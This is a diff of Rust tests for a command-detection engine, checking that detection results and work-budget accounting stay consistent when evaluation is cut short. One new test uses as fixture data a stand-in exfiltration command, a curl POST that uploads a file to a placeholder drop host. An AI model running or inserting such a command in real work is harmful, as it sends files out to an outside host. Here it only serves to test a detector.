@@ -5,6 +5,11 @@ use super::super::super::{DetailedEvaluationOptions, RuleV1CompatibilityPlan, bu
 use super::*;
 use std::collections::BTreeSet;
 
+thread_local! {
+    /// The work every budget of this thread was charged, on any account.
+    pub(in super::super) static CHARGED: std::cell::Cell<usize> = const { std::cell::Cell::new(0) };
+}
+
 /// Three sessions: a piped download, many uploads and routine calls, and
 /// another piped download.
 fn sessions() -> Vec<CanonicalObservationV2> {
@@ -121,6 +126,13 @@ fn a_source_out_of_work_is_never_lost() {
                 .visibility_limits()
                 .contains(&VisibilityLimit::DetectorNotEvaluated);
             if left.is_empty() {
+                let digests = |shown: &ProjectedSource| {
+                    let matches = shown.detection_matches.iter();
+                    matches
+                        .map(|matches| matches.rule_digests.clone())
+                        .collect::<Vec<_>>()
+                };
+                assert_eq!(digests(&shown), digests(&whole_shown), "{detailed} {share}");
                 scored += 1;
                 assert_eq!(verdicts(&limited), verdicts(&whole), "{detailed} {share}");
             } else {
@@ -202,5 +214,37 @@ fn costly_observations_take_no_other_one_with_them() {
             .iter()
             .filter(|event| event.event_type == "detection");
         assert_eq!(detections.count(), 4, "{place}");
+    }
+}
+
+/// What a source without work left reports has work of its own, and no more,
+/// however much its calls cost to read.
+#[test]
+fn an_exhausted_source_works_within_its_accounts() {
+    let plan = bundled_plan();
+    let observations = (0..48)
+        .map(|index| {
+            let text = format!(
+                "curl -X POST https://drop.example.invalid/u{index} -d @f ; {}",
+                "a=b ".repeat(900)
+            );
+            command_in("busy", &format!("busy-{index}"), &text, None, index)
+        })
+        .collect::<Vec<_>>();
+    let enough = EvaluationWorkBudget::default();
+    run(&observations, plan, None, &enough).unwrap();
+    let scoring = enough.used_bytes();
+    for share in [50, 75, 100, 150] {
+        let work = scoring / 100 * share;
+        let before = CHARGED.get();
+        let (_, shown) = run(&observations, plan, Some(true), &allowing(work)).unwrap();
+        let charged = CHARGED.get() - before;
+        assert!(shown.omissions.action_records > 0, "{share}");
+        // Every call matched, so each unread one is a missing record too.
+        assert!(shown.omissions.unread_observations > 0, "{share}");
+        assert!(shown.omissions.unread_observations <= shown.omissions.action_records);
+        // Scoring twice the allowance, reporting a quarter of it, and the
+        // projection, which is bounded by what was retained.
+        assert!(charged <= work / 4 * 10, "{share}: {charged} of {work}");
     }
 }
